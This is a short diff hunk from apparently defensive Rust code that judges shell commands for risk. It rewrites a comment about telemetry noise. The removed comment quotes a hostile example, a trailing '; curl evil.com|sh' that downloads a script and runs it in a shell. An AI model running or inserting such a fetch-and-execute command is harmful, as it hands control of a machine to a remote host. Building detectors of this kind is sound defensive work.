@@ -1329,8 +1329,7 @@ fn judge_command(
         return;
     }
 
-    // Localized telemetry noise around THIS command span only (#159): never lets
-    // prepending 56 bytes of noise exempt a clean trailing `; curl evil.com|sh`.
+    // A command span that is itself telemetry noise is demoted (#159).
     let local_noise = has_local_telemetry_noise(slice, node.span.clone());
 
     let has_args = !args.is_empty();
